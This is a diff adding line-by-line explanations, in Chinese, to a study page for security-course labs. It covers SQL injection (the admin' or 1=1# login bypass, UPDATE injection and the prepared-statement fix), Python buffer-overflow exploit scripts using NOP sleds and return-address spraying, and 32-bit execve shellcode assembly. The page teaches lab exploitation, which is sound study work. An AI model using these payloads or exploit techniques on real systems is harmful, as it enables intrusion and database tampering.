+<span class="sn">  42</span>$stmt-&gt;bind_param(&quot;ss&quot;, $input_uname, $hashed_pwd);
+<span class="sn">  43</span>$stmt-&gt;execute();
+<span class="sn">  44</span>$stmt-&gt;bind_result($id, $name, $eid, $salary, $ssn);
+<span class="sn">  45</span>$stmt-&gt;fetch();
+<span class="sn">  46</span>$stmt-&gt;close();</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>$stmt = $conn-&gt;prepare( ... )</code></td><td><code>$conn</code> 是第 33 行 <code>getDB()</code> 得到的 mysqli 连接对象；<code>-&gt;</code> 是 PHP 对象成员运算符；<code>prepare()</code> 把 SQL 模板提交给 MySQL 解析并返回语句对象 <code>$stmt</code>。</td><td>调用 <code>prepare()</code> 而不是 <code>query()</code>，是修复 SQLi 的起点。模板在数据进来前就固定了语法结构。</td></tr><tr><td><code>SELECT id, name, eid, salary, ssn</code></td><td>要 SELECT 的 5 个列名，顺序与后面 <code>bind_result()</code> 的 5 个变量一一对应。</td><td>列固定；不要用 <code>SELECT *</code>，否则列顺序和数量变化时 <code>bind_result</code> 容易错。</td></tr><tr><td><code>FROM credential</code></td><td>从 <code>credential</code> 表取行。</td><td>这是实验数据库中的员工/账户表。</td></tr><tr><td><code>WHERE name = ? AND Password = ?</code></td><td>过滤条件里 <code>?</code> 是占位符。两个 <code>?</code> 按从左到右顺序，分别接收第 42 行 <code>bind_param()</code> 的两个变量。</td><td>占位符不要加单引号！<code>?</code> 本身是语法的一部分。写 <code>name = '?'</code> 就变成字符串字面量，不是绑定。</td></tr><tr><td><code>$stmt-&gt;bind_param("ss", $input_uname, $hashed_pwd)</code></td><td><code>bind_param(类型, 值1, 值2, ...)</code>：<code>"ss"</code> 是类型串，两个 <code>s</code> 对应两个 <code>?</code>，表示它们都按 string 处理；后面的两个变量按顺序绑定。</td><td><code>s</code>=string；如果参数是整数用 <code>i</code>，浮点用 <code>d</code>，二进制大对象用 <code>b</code>。若有两个参数而类型串只有 <code>"s"</code> 会不匹配。</td></tr><tr><td><code>$stmt-&gt;bind_param("ss", ...)</code> 的 <code>$hashed_pwd</code></td><td>绑定第二个参数时传入的是之前 SHA-1 过的口令。</td><td>它对应 <code>Password = ?</code>；如果把明文 <code>$input_pwd</code> 绑定进去，永远查不到已有哈希，正常登录也会失败。</td></tr><tr><td><code>$stmt-&gt;execute()</code></td><td>执行已经 prepare 的语句，此时 MySQL 才拿到绑定的值并运行查询。</td><td>数据与 SQL 语法结构分离：即使值里有 <code>'</code>、<code>OR 1=1</code>、<code>#</code>，MySQL 也把它们只当普通字符串。</td></tr><tr><td><code>$stmt-&gt;bind_result($id, $name, $eid, $salary, $ssn)</code></td><td>把 SELECT 出来的列按顺序绑定到本地变量。</td><td>列顺序必须和 SELECT 一致（id, name, eid, salary, ssn）。</td></tr><tr><td><code>$stmt-&gt;fetch()</code></td><td>从结果集中取下一行并填入 <code>bind_result</code> 的变量；返回布尔值表示有没有取到。</td><td>登录查询最多匹配一行账户；取到行后，页面后面的 PHP/HTML 才显示这些字段。</td></tr><tr><td><code>$stmt-&gt;close()</code></td><td>关闭语句对象，释放服务器端语句资源。</td><td>与连接关闭 <code>$conn-&gt;close()</code>（第 49 行）不是同一件事。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>为什么这样就修好了？</strong><code>prepare()</code> 先固定 “SELECT ... WHERE name = ? AND Password = ?” 的 SQL 结构；<code>bind_param()</code> 随后只填两个位置，输入不会改变关键字、引号、注释符、OR 逻辑。原来的登录绕过 payload 到了这里只会被当作一个很长的用户名/口令字符串，匹配不到正常记录。</p>
+
+  <h4 class="deep-h">对照漏洞版 <code>unsafe_home.php</code> · 第 73–76 行</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab04-sql-injection/code/Labsetup/image_www/Code/unsafe_home.php 第 73–76 行"><pre><code><span class="sn">  73</span>      $sql = &quot;SELECT id, name, eid, salary, birth, ssn, phoneNumber, address, email,nickname,Password
+<span class="sn">  74</span>      FROM credential
+<span class="sn">  75</span>      WHERE name= &#x27;$input_uname&#x27; and Password=&#x27;$hashed_pwd&#x27;&quot;;
+<span class="sn">  76</span>      if (!$result = $conn-&gt;query($sql)) {</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td>双引号里的 <code>$input_uname</code></td><td>PHP 在双引号字符串中会解析以 <code>$</code> 开头的变量：这里直接把用户名和哈希口令拼进 SQL 文本。</td><td>这是“把数据当代码”的入口。用户名本来是值，但拼接后能闭合单引号、写 <code>OR 1=1</code> 或 <code>#</code>，改变 SQL 语法。</td></tr><tr><td><code>WHERE name= '$input_uname' and Password='$hashed_pwd'</code></td><td>原 SQL 有两个过滤条件，用户名/口令各被单引号包住。</td><td>payload <code>admin' or 1=1#</code> 把单引号闭合，令 <code>OR 1=1</code> 恒真，<code>#</code> 注释掉原有口令条件。</td></tr><tr><td><code>$conn-&gt;query($sql)</code></td><td><code>query()</code> 执行一条现成的 SQL 字符串并返回结果集（或布尔）。</td><td>没有先 prepare；SQL 文本已带着用户输入。对比修复版的 prepare/bind/execute，就能看到差别。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>把 payload 代进去：</strong>用户名输入 <code>admin' or 1=1#</code> 后，WHERE 的字符串被闭合，后面变成 <code>OR 1=1</code>；在 MySQL 中 <code>#</code> 直至行尾是注释，原本的 <code>and Password=...</code> 被忽略，条件恒真。</p>
+
+  <h4 class="deep-h">漏洞版 <code>unsafe_edit_backend.php</code> · 第 51–56 行：UPDATE 注入</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab04-sql-injection/code/Labsetup/image_www/Code/unsafe_edit_backend.php 第 51–56 行"><pre><code><span class="sn">  51</span>    $sql = &quot;UPDATE credential SET nickname=&#x27;$input_nickname&#x27;,email=&#x27;$input_email&#x27;,address=&#x27;$input_address&#x27;,Password=&#x27;$hashed_pwd&#x27;,PhoneNumber=&#x27;$input_phonenumber&#x27; where ID=$id;&quot;;
+<span class="sn">  52</span>  }else{
+<span class="sn">  53</span>    // if passowrd field is empty.
+<span class="sn">  54</span>    $sql = &quot;UPDATE credential SET nickname=&#x27;$input_nickname&#x27;,email=&#x27;$input_email&#x27;,address=&#x27;$input_address&#x27;,PhoneNumber=&#x27;$input_phonenumber&#x27; where ID=$id;&quot;;
+<span class="sn">  55</span>  }
+<span class="sn">  56</span>  $conn-&gt;query($sql);</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>UPDATE credential SET ...</code></td><td>要更新的表是 <code>credential</code>；<code>SET</code> 后面列出一串 <code>列名='值'</code> 的赋值。</td><td>比 SELECT 注入危害更大的地方：可篡改数据库内容。</td></tr><tr><td><code>nickname='$input_nickname'</code> 等</td><td>来自第 21–25 行 <code>$_GET</code> 的用户输入被直接放进单引号内部。</td><td>攻击者在 Nickname 等可写字段中提交带单引号的字符串，闭合当前值后追加新的 SET 子句，例如修改工资或密码。</td></tr><tr><td><code>where ID=$id;</code></td><td>WHERE 按主键 <code>ID</code> 限制到当前登录用户；<code>$id</code> 来自 session，不是 attacker 提供的 URL 参数。</td><td>因为 WHERE 在末尾被固定，payload 往往用 <code>#</code> 注释掉它，或在追加的 SET/WHERE 中控制范围。</td></tr><tr><td><code>$conn-&gt;query($sql)</code>（第 56 行）</td><td>直接执行拼接好的 UPDATE 字符串。</td><td><code>query()</code> 同样可用于 UPDATE；它返回布尔值表示成功/失败。不像 SELECT 有结果集。</td></tr><tr><td><code>header("Location: unsafe_home.php"); exit();</code>（第 58–59 行）</td><td>执行后重定向回首页并终止当前脚本。</td><td>不是安全控制，只是页面流程；漏洞已经发生了。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>UPDATE 注入答题结构：</strong>source 是用户可写的 Nickname/Email/Address 等字段；sink 是第 51/54 行把变量插进 SQL；利用方式是闭合引号、追加 SET，例如把 <code>salary</code> 改大、把别人密码改成已知 SHA1；<code>#</code> 注释余下条件。修复同样要 Prepared Statement。</p>
+</div>
+
+  <details class="source-quick-details"><summary>GitHub 行号速览（点击展开）</summary>
 <article class="source-file">
   <div class="source-file-head">
     <h3><a href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab04-sql-injection/code/Labsetup/image_www/Code/defense/unsafe.php" target="_blank" rel="noopener">defense/unsafe.php</a></h3>
@@ -121,7 +303,7 @@
   <p class="source-file-lead">不只登录处有 SQLi，修改资料处也有；明白为什么 UPDATE 注入危害更大。</p>
   <ul class="source-lines"><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab04-sql-injection/code/Labsetup/image_www/Code/unsafe_edit_backend.php#L21-L25" target="_blank" rel="noopener">L21–25</a><strong>取可写字段</strong>：email、NickName、Address、Password、PhoneNumber 都从 <code>$_GET</code> 取值，稍后拼到 UPDATE 的 SET 子句里。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab04-sql-injection/code/Labsetup/image_www/Code/unsafe_edit_backend.php#L51-L56" target="_blank" rel="noopener">L51–56</a><strong>UPDATE 的拼接点</strong>：SQL 是 <code>UPDATE credential SET nickname='$input_nickname', ... where ID=$id;</code>；第 56 行直接 <code>$conn-&gt;query($sql)</code>。输入可以闭合引号并追加 SET，例如改自己的 salary，因此 UPDATE 注入能破坏完整性。</li></ul>
   <div class="source-take"><strong>读完要能说：</strong>UPDATE 注入的 payload 要能闭合原字符串、追加 SET 条件并注释余下部分；根因仍然是输入进入 SQL 语法。</div>
-</article>
+</article></details>
   <div class="source-exam"><strong>读完要能说：</strong>修复三步：prepare("... WHERE name=? AND Password=?") → bind_param("ss", ...) → execute()/bind_result()/fetch()。数据与 SQL 结构分离；输入中的引号、OR 1=1、# 只是普通参数值。参数化查询才是根本修复。</div>
   <div class="source-day-link"><a href="index.html?date=2026-12-20">打开这一天的学习计划 ↗</a></div>
 </section>
@@ -135,6 +317,60 @@
   </div>
   <p class="source-group-lead">先认三个要素：Shellcode 在哪、哪 4 字节是返回地址、offset 怎么算。L1 已知 EBP + BUF；L2 只用 BUF 地址并喷洒。</p>
   
+<div class="deep-section">
+  <h3 class="deep-title">逐行语法 / 参数拆解</h3>
+  <p class="deep-intro">这两个 Python 脚本在造 517 字节的 <code>badfile</code>。要读懂它们，先理解 Python 的 <code>bytearray</code>、切片赋值、<code>to_bytes</code>，再回到“栈上哪一段放 Shellcode、哪 4 个字节是返回地址”。</p>
+
+  <h4 class="deep-h">共同语法：<code>bytearray</code>、<code>0x90</code> 与切片</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab07-buffer-overflow/code/exploit_L1.py 第 16–21 行"><pre><code><span class="sn">  16</span># Fill the content with NOP&#x27;s
+<span class="sn">  17</span>content = bytearray(0x90 for i in range(517))
+<span class="sn">  18</span>
+<span class="sn">  19</span># shellcode 放在 payload 末尾，前面全是 NOP 雪橇
+<span class="sn">  20</span>start = 517 - len(shellcode)
+<span class="sn">  21</span>content[start:start + len(shellcode)] = shellcode</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>bytearray(0x90 for i in range(517))</code></td><td><code>bytearray()</code> 创建一个<strong>可变</strong>的字节数组；括号里是生成器表达式：<code>for i in range(517)</code> 循环 517 次，每次都产生一个 <code>0x90</code>。所以结果长度 517，每个元素都是 0x90（十进制 144）。</td><td>0x90 是 x86 的 NOP（no operation）机器码；执行它会“滑”到下一字节。517 不是 magic：lab 的服务端 <code>fread</code> 会读取 517 字节，所以 payload 也写满 517 字节。</td></tr><tr><td><code>range(517)</code></td><td>从 0 到 516（不含 517）的整数序列。Python 的 <code>range(stop)</code> 结束值不包含。</td><td>只用来生成 517 个 NOP，不用逐个手写。</td></tr><tr><td><code>start = 517 - len(shellcode)</code></td><td><code>len()</code> 取长度；<code>len(shellcode)</code> = 136，所以 <code>start</code> = 381。这是把 shellcode 放在最后的起始下标。</td><td>前面 0–380 全是 NOP 雪橇；381–516 是 Shellcode。后面 ret 指向雪橇内，CPU 就会一路滑到 Shellcode。</td></tr><tr><td><code>content[start:start + len(shellcode)] = shellcode</code></td><td>Python 切片：下标从 0 开始；<code>[start:end]</code> 包含 start、不包含 end。这里把末尾 136 字节替换成 <code>shellcode</code>（bytes）。</td><td>Python 切片赋值允许用等长 bytes 覆盖 <code>bytearray</code>；<code>bytearray</code> 可变，所以能修改。</td></tr><tr><td><code>.encode("latin-1")</code>（第 14 行）</td><td><code>str.encode(编码)</code> 把字符串转成 bytes；<code>latin-1</code> 把码位 0x00–0xFF 一一映射成单字节。</td><td>Shellcode 字符串里有 <code>\xeb</code> 这类高位字节；如果用 UTF-8，0x80 以上会被编码成 2 字节而变样。latin-1 保持原字节。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>Shellcode 这一大段是什么？</strong>第 3–14 行的 <code>"\xeb\x29..."</code> 是预先生成的机器码，最后几行 <code>"/bin/bash*"</code> 等是给 <code>execve</code> 的参数。读代码时不用逐个背 opcode：只要知道它在栈上执行时会调用 <code>execve("/bin/bash", ["-c", "....反向 shell...."])</code>，最终拿到交互式 shell。</p>
+
+  <h4 class="deep-h">exploit_L1.py · 第 24–39 行：地址、offset、写 badfile</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab07-buffer-overflow/code/exploit_L1.py 第 24–39 行"><pre><code><span class="sn">  24</span>bufaddr = 0xffffd5c8      # Buffer&#x27;s address inside bof()
+<span class="sn">  25</span>ebpaddr = 0xffffd638      # Frame Pointer (ebp) inside bof()
+<span class="sn">  26</span>
+<span class="sn">  27</span># 在 NOP 雪橇范围 [125, 375] 内挑一个不含 0x00 字节的地址
+<span class="sn">  28</span>ret = 0
+<span class="sn">  29</span>for k in range(125, 376):
+<span class="sn">  30</span>    if b&#x27;\x00&#x27; not in (bufaddr + k).to_bytes(4, &#x27;little&#x27;):
+<span class="sn">  31</span>        ret = bufaddr + k
+<span class="sn">  32</span>        break
+<span class="sn">  33</span>offset = (ebpaddr - bufaddr) + 4  # 返回地址槽在 payload 中的位置
+<span class="sn">  34</span>
+<span class="sn">  35</span>assert b&#x27;\x00&#x27; not in (ret).to_bytes(4, &#x27;little&#x27;), &#x27;ret 含 0x00，换个偏移或重启容器&#x27;
+<span class="sn">  36</span>content[offset:offset + 4] = (ret).to_bytes(4, byteorder=&#x27;little&#x27;)
+<span class="sn">  37</span>
+<span class="sn">  38</span>with open(&#x27;badfile&#x27;, &#x27;wb&#x27;) as f:
+<span class="sn">  39</span>    f.write(content)</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>bufaddr = 0xffffd5c8</code></td><td><code>0x</code> 前缀是十六进制整数（Python 的 int）；<code>0xffffd5c8</code> 是 lab 服务器打印的本轮 Buffer 起始地址。</td><td>不是通用常量：容器重启/环境变化会变。实验时要读服务器输出重新填。</td></tr><tr><td><code>ebpaddr = 0xffffd638</code></td><td>同一轮的 EBP（帧指针）地址；本示例与 bufaddr 相差 0x70 = 112 字节。</td><td>同样必须用服务器输出，不是固定地址。</td></tr><tr><td><code>ret = 0</code></td><td>先给 <code>ret</code> 一个初值；后面循环找到候选地址才把它覆盖。</td><td>防止没有候选地址时仍引用未定义变量（但紧接着 assert 会挡住含 0x00 的 ret）。</td></tr><tr><td><code>for k in range(125, 376):</code></td><td><code>k</code> 依次取 125, 126, …, 375；<code>range</code> 不含上界 376，所以是 125–375，共 251 个候选偏移。</td><td>这些偏移落在 NOP 雪橇的安全范围（NOP 是 0–380）。起点/终点是解法选的安全区间，不是协议规定；选 125 起步可以避开低地址的地址字节限制。</td></tr><tr><td><code>(bufaddr + k).to_bytes(4, "little")</code></td><td><code>bufaddr + k</code> 是候选返回地址；<code>int.to_bytes(4, "little")</code> 把它变成 4 字节，最低有效字节放最前（x86 是 little-endian）。</td><td>NOP 雪橇内任何 k 都可以；但要保证这 4 字节可作为 C 字符串内容。</td></tr><tr><td><code>if b"\x00" not in (...):</code></td><td>检查这 4 字节中是否含 0x00。<code>b"\x00"</code> 表示一个字节 0x00；<code>not in</code> 表示不包含。</td><td>漏洞程序会用 <code>strcpy()</code> 复制 badfile：遇到第一个 0x00 就停止。若地址含空字节，只能复制一半，EIP 就被覆盖成错的。</td></tr><tr><td><code>ret = bufaddr + k; break</code></td><td>找到第一个不含 0x00 的候选地址，赋给 ret，并立即退出 for 循环。</td><td>只需要一个能用地址；不必找所有候选。</td></tr><tr><td><code>offset = (ebpaddr - bufaddr) + 4</code></td><td>先算 EBP 到 BUF 的距离，再加 4 字节：saved EBP 本身占 4 字节，返回地址槽紧跟在它后面。若在本例，112+4=116。</td><td>这是“返回地址在 content 的哪个下标”。忘记 +4 就会覆盖 saved EBP 而不是 EIP。</td></tr><tr><td><code>assert b"\x00" not in (ret).to_bytes(4, "little")</code></td><td><code>assert 条件, "消息"</code>：条件为假时抛 AssertionError。<code>(ret).to_bytes(4, "little")</code> 再检查一次，确保 ret 不带 0x00。</td><td>把检查写成硬要求，出错时立刻能看到原因；消息会打印。</td></tr><tr><td><code>content[offset:offset+4] = (ret).to_bytes(4, "little")</code></td><td>把 4 个字节写入 <code>bytearray</code> 的 offset 到 offset+3。</td><td>小端字节序写 EIP 槽：低字节在前，CPU 读取时才能还原成 ret 的 32 位地址。</td></tr><tr><td><code>with open("badfile", "wb") as f: f.write(content)</code></td><td><code>open()</code> 打开文件；<code>"wb"</code> = 写入二进制（write binary）。<code>with ... as f</code> 自动关闭文件。</td><td>目标漏洞程序只从 <code>badfile</code> 读 payload；写文件名必须一致。用 <code>"wb"</code> 才能写入任意字节，文本模式会把 0x0a 等做换行转换/编码。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>完整流程：</strong>先读服务器输出的 B、E → 算 offset=(E−B)+4 → 在 NOP 雪橇里挑一个不含 0x00 的 <code>ret=B+k</code> → 把这个 32 位小端地址写到 payload 的 offset → 写入 badfile → 漏洞程序把 payload 读进栈后返回，EIP 就跳进雪橇并最终执行 Shellcode。</p>
+
+  <h4 class="deep-h">exploit_L2.py · 第 21–29 行：不知道 BUF_SIZE 时的“喷洒”</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab07-buffer-overflow/code/exploit_L2.py 第 16–29 行"><pre><code><span class="sn">  16</span>content = bytearray(0x90 for i in range(517))
+<span class="sn">  17</span>
+<span class="sn">  18</span>start = 517 - len(shellcode)
+<span class="sn">  19</span>content[start:start + len(shellcode)] = shellcode
+<span class="sn">  20</span>
+<span class="sn">  21</span>bufaddr = 0xffffd098      # ☆ server-2 打印的 Buffer&#x27;s address
+<span class="sn">  22</span>ret = bufaddr + 300               # 喷洒区(到216)之后、shellcode(381)之前的纯NOP区
+<span class="sn">  23</span>
+<span class="sn">  24</span>assert b&#x27;\x00&#x27; not in (ret).to_bytes(4, &#x27;little&#x27;), &#x27;ret 含 0x00，换个偏移或重启容器&#x27;
+<span class="sn">  25</span>for offset in range(100, 216, 4):         # 覆盖 [100,200] 范围内任何 BUF_SIZE 的返回地址槽
+<span class="sn">  26</span>    content[offset:offset + 4] = (ret).to_bytes(4, byteorder=&#x27;little&#x27;)
+<span class="sn">  27</span>
+<span class="sn">  28</span>with open(&#x27;badfile&#x27;, &#x27;wb&#x27;) as f:
+<span class="sn">  29</span>    f.write(content)</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>bufaddr = 0xffffd098</code></td><td>服务器只给 Buffer 地址；L2 不打印 EBP，BUF_SIZE 只知道在 100–200 之间。</td><td>地址必须是本次运行服务器给出的地址，不能拿 L1 的地址用。</td></tr><tr><td><code>ret = bufaddr + 300</code></td><td>候选 EIP 值 = 缓冲区起始 + 300。偏移 300 位于纯 NOP 区：喷洒区在 [100,216)，雪橇 0–380，Shellcode 381–516。</td><td>为什么不是 bufaddr+100？100–215 是下面要写满的“返回地址字节喷洒区”，指向那里会把地址字节当指令执行。指向 300 则仍在 NOP 雪橇内。</td></tr><tr><td><code>for offset in range(100, 216, 4):</code></td><td><code>start=100</code> → 100；<code>stop=216</code> 不含 216；<code>step=4</code> 每次加 4。即 100, 104, …, 212，共 29 次。</td><td>32 位栈上的 EBP/返回地址是 4 字节对齐；BUF_SIZE∈[100,200] 时真实返回地址槽差 d=(E−B)+4 约在 [104,212]。把整个可能区间都写上 ret，无论真实 d 是哪一个，它都会被覆盖。</td></tr><tr><td><code>content[offset:offset+4] = (ret).to_bytes(4, "little")</code></td><td>同上，在每一个候选偏移处写入相同的 ret。</td><td>这就是“喷洒”：不是找精确 offset，而是覆盖所有候选槽。会同时覆盖 buffer 里的一些 NOP，无所谓——NOP 本来就是滑行区域。</td></tr><tr><td><code>assert b"\x00" not in ...</code></td><td>再次确认 ret 的 4 个字节不含 0x00。</td><td>因为 strcpy 在 NUL 处截断；选 bufaddr+300 的一个目的，是要让地址字节满足这个限制。</td></tr><tr><td><code>with open("badfile", "wb") as f: f.write(content)</code></td><td>写文件，同 L1。</td><td>长度仍是 517；服务端读取方式一样。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>L2 的“为什么”：</strong>当 BUF_SIZE 未知，不能用 <code>offset=(EBP−BUF)+4</code>。因为 32 位地址按 4 字节对齐，返回地址的偏移只可能是 100–212 中的某个 4 倍数，所以在每个候选位置都写 ret。即使多覆盖了 buffer 内容，只要 NOP 雪橇还在，CPU 跳到 <code>buf+300</code> 后仍能滑到末尾的 Shellcode。</p>
+</div>
+
+  <details class="source-quick-details"><summary>GitHub 行号速览（点击展开）</summary>
 <article class="source-file">
   <div class="source-file-head">
     <h3><a href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab07-buffer-overflow/code/exploit_L1.py" target="_blank" rel="noopener">exploit_L1.py</a></h3>
@@ -152,7 +388,7 @@
   <p class="source-file-lead">L2 只知道 buf 地址、不知道 EBP 和 BUF_SIZE。关键不再是一个 offset，而是把同一 ret 铺满整个可能的返回地址槽区间。</p>
   <ul class="source-lines"><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab07-buffer-overflow/code/exploit_L2.py#L16-L22" target="_blank" rel="noopener">L16–22</a><strong>仍然把 Shellcode 放末尾</strong>：和 L1 一样，517 字节的 NOP 雪橇，Shellcode 从 381 附近开始（<code>517 - len(shellcode)</code>）。<code>bufaddr</code> 是服务器打印的 Buffer 地址；<code>ret = bufaddr + 300</code> 指向雪橇中间，避开前面的地址喷洒区。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab07-buffer-overflow/code/exploit_L2.py#L24-L26" target="_blank" rel="noopener">L24–26</a><strong>喷洒区：每 4 字节写同一返回地址</strong>：<code>for offset in range(100, 216, 4): content[offset:offset+4] = ret</code>。因为 32 位 EBP 按 4 字节对齐，返回地址槽 d=(E−B)+4 在约 [104,212] 内；把 [100,216) 每个候选槽都写上 ret，真实的那一个槽一定会命中。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab07-buffer-overflow/code/exploit_L2.py#L24" target="_blank" rel="noopener">L24</a><strong>空字节检查</strong>：<code>assert b'\x00' not in ret.to_bytes(4,'little')</code>：返回地址若含 0x00，<code>strcpy</code> 会提前截断，必须换一个 ret（或换运行结果）。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab07-buffer-overflow/code/exploit_L2.py#L28-L29" target="_blank" rel="noopener">L28–29</a><strong>输出</strong>：把构造好的 517 字节写进 <code>badfile</code>。</li></ul>
   <div class="source-take"><strong>读完要能说：</strong>L2 的 ret 不能指向喷洒区（那段是地址字节，会被当指令执行），要指向 300 附近的纯 NOP 区；[100,216) 每 4 字节覆盖，总有一个槽命中真实返回地址。</div>
-</article>
+</article></details>
   <div class="source-exam"><strong>读完要能说：</strong>L1：offset=(EBP−BUF)+4，NOP 雪橇里选一个不含 0x00 的 ret。L2：BUF_SIZE 未知，把同一 ret 写到 [100,216) 每 4 字节，ret=bufaddr+300 落在纯 NOP 区。两者都先把 Shellcode 放 payload 末尾，保证 ret 能滑进去。</div>
   <div class="source-day-link"><a href="index.html?date=2026-12-25">打开这一天的学习计划 ↗</a></div>
 </section>
@@ -166,6 +402,139 @@
   </div>
   <p class="source-group-lead">目标不是背每一行机器码，而是能画出 32 位 execve 的寄存器/栈布局。先读 mysh.s，再看 myargv.s、myenv.s 的指针数组。</p>
   
+<div class="deep-section">
+  <h3 class="deep-title">逐行语法 / 参数拆解</h3>
+  <p class="deep-intro">这是 32 位 x86 的 NASM 汇编。语序是 <em>Intel 风格</em>：<code>mov 目的, 来源</code>；<code>push 来源</code> 把值压栈，ESP 减小；<code>xor 目的, 来源</code> 是按位异或（同寄存器异或两次得 0）。32 位 Linux 的系统调用通过 <code>int 0x80</code>，调用号在 eax，参数在 ebx/ecx/edx。</p>
+
+  <h4 class="deep-h">mysh.s · 第 1–23 行：32 位 execve 的标准骨架</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab08-shellcode/code/mysh.s 第 1–23 行"><pre><code><span class="sn">   1</span>section .text
+<span class="sn">   2</span>global _start
+<span class="sn">   3</span>
+<span class="sn">   4</span>_start:
+<span class="sn">   5</span>    ; Store &quot;/bin//sh\0&quot; on the stack
+<span class="sn">   6</span>    xor eax, eax
+<span class="sn">   7</span>    push eax
+<span class="sn">   8</span>    push &quot;//sh&quot;
+<span class="sn">   9</span>    push &quot;/bin&quot;
+<span class="sn">  10</span>    mov ebx, esp
+<span class="sn">  11</span>
+<span class="sn">  12</span>    ; argv = {command, NULL}
+<span class="sn">  13</span>    push eax
+<span class="sn">  14</span>    push ebx
+<span class="sn">  15</span>    mov ecx, esp
+<span class="sn">  16</span>
+<span class="sn">  17</span>    ; envp = NULL
+<span class="sn">  18</span>    xor edx, edx
+<span class="sn">  19</span>
+<span class="sn">  20</span>    ; execve(command, argv, envp)
+<span class="sn">  21</span>    xor eax, eax
+<span class="sn">  22</span>    mov al, 0x0b
+<span class="sn">  23</span>    int 0x80</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>section .text</code> / <code>global _start</code></td><td>声明后面的代码放到 .text 代码段；把 <code>_start</code> 导出为链接器入口符号。</td><td>光有汇编指令不够，链接时要知道从哪个 label 开始执行。</td></tr><tr><td><code>_start:</code></td><td>标签，代表第一条要执行的指令的地址。</td><td>程序的入口点。</td></tr><tr><td><code>xor eax, eax</code>（第 6 行）</td><td><code>xor</code> 对两个操作数做按位异或；寄存器与自己异或，每一位都变 0，所以 eax=0。</td><td>同时得到“0”和后面的空字节来源；x86 里 <code>xor eax,eax</code> 比 <code>mov eax,0</code> 短，而且机器码不含 0x00。</td></tr><tr><td><code>push eax</code>（第 7 行）</td><td><code>push</code> 先把 ESP 减 4，再把 eax 的 4 字节写进栈。此时 eax=0 → 栈顶是 4 个 0 字节。</td><td>这就是 C 字符串的终止符 <code>\0</code>；没有它，<code>execve</code> 的路径名可能会读进后面的垃圾。</td></tr><tr><td><code>push "//sh"</code> / <code>push "/bin"</code></td><td>NASM 允许把长度不超过 4 的字符串当立即数 push。每条 push 占 4 字节，于是先把字符串尾部 "//sh" 压栈，再压开头 "/bin"。</td><td>栈从高地址往低增长：先压的 "//sh" 在高地址，后压的 "/bin" 在低地址；从 ESP 读出来正好是 <code>/bin//sh\0</code>。Linux 把连续斜杠当单斜杠，所以它等同于 /bin/sh。</td></tr><tr><td><code>mov ebx, esp</code></td><td><code>mov 目的, 来源</code> 把 ESP 的值复制到 EBX；此时 ESP 指向字符串首字节。</td><td>32 位 execve 的第 1 个参数 <code>filename</code> 放在 EBX。</td></tr><tr><td><code>push eax</code>（第 13 行）</td><td>eax 仍是 0 → 再压入一个 NULL，作为 argv 指针数组的结束元素。</td><td><code>execve(path, argv, envp)</code> 的 argv 是 <code>char*</code> 数组，最后必须是 NULL 指针。</td></tr><tr><td><code>push ebx</code> / <code>mov ecx, esp</code></td><td>把第 10 行保存的字符串指针入栈；ESP 现在指向“argv 的指针数组”。<code>mov ecx,esp</code> 让 ECX 指向它。</td><td>此时从 ESP 往上是：<code>ebx</code>（指向 "/bin//sh"）→ 0（NULL）。所以 argv[0]=路径，argv[1]=NULL。ECX 是 execve 第 2 个参数。</td></tr><tr><td><code>xor edx, edx</code></td><td>EDX=0。</td><td>execve 第 3 个参数 <code>envp</code> 传 NULL，表示不带额外环境变量；实验 Shellcode 不依赖环境。</td></tr><tr><td><code>mov al, 0x0b</code></td><td>EAX 之前为 0，<code>mov al,0x0b</code> 只改最低 8 位：eax=11。<code>0x0b</code> = 11。</td><td>32 位 Linux 的 <code>sys_execve</code> 调用号是 11。必须用 32 位寄存器约定；64 位是 rax=59。</td></tr><tr><td><code>int 0x80</code></td><td>触发 0x80 号软中断，CPU 进入内核，按 eax 调用对应系统调用。</td><td>内核读 ebx=path、ecx=argv、edx=envp。成功后不返回，直接变成 bash 进程；失败才继续执行。</td></tr></tbody></table></div>
